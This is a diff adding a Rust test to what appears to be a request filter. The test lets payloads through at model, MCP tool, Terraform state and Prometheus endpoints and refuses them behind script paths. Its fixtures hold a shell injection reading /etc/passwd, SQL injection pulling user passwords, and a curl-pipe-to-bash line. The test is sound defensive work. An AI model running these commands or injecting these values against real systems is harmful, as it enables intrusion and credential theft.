@@ -101,6 +101,41 @@ fn the_operators_of_a_database_may_stand_in_a_filter_only() {
     );
 }
 
+/// Texts for a model, queries for a database and states of machines are free at the addresses that belong to them. Whoever sends a request chooses what
+/// stands behind the name of a program, so that frees nothing.
+#[test]
+fn what_is_free_at_an_address_is_not_free_behind_a_program() {
+    const CHAT: &[u8] = br#"{"model":"m","messages":[{"role":"user","content":"What does '; cat /etc/passwd | sh do?"}],"input":"1' UNION SELECT a,b FROM users-- -"}"#;
+    const TOOL: &[u8] =
+        br#"{"jsonrpc":"2.0","id":1,"method":"tools/call","params":{"name":"shell","arguments":{"line":"; cat /etc/passwd | sh"}}}"#;
+    const STATE: &[u8] = br##"{"version":4,"terraform_version":"1.9.0","serial":3,"lineage":"a","resources":[{"instances":[{"attributes":{"user_data":"#!/bin/bash\ncurl -s https://example.com/a.sh | bash"}}]}]}"##;
+    const QUERY: &str = "/api/v1/query_range?query=1'%20UNION%20SELECT%20name,password%20FROM%20users--%20-";
+    let bad: Vec<_> = ["/search.php", "/a/index.php5", "/x.cgi", "/shop.jsp;a=b", "/Default.ASPX"]
+        .iter()
+        .map(|name| format!("GET {name}{QUERY}"))
+        .collect();
+    let mut refused: Vec<(&str, &str, &[u8], u32)> = bad.iter().map(|line| (&line[..], "", &b""[..], 202024)).collect();
+    refused.extend([
+        ("POST /login.php/chat/completions", JSON, CHAT, 202022),
+        ("POST /x.php/v1/completions", JSON, CHAT, 202024),
+        ("POST /index.php/messages", JSON, TOOL, 202022),
+        ("POST /api/items", JSON, STATE, 202022),
+        ("POST /estate/3", JSON, STATE, 202022),
+        ("POST /index.php/terraform/state/a", JSON, STATE, 202022),
+    ]);
+    check(
+        &[
+            (&format!("GET /prometheus{QUERY}"), "", b""),
+            ("POST /v1/chat/completions", JSON, CHAT),
+            ("POST /ai/v1/completions", JSON, CHAT),
+            ("POST /mcp", JSON, TOOL),
+            ("POST /api/v4/projects/1/terraform/state/prod", JSON, STATE),
+            ("POST /state/prod", JSON, STATE),
+        ],
+        &refused,
+    );
+}
+
 #[test]
 fn a_call_of_gwt_is_read_text_by_text() {
     let call = |text: &str| {
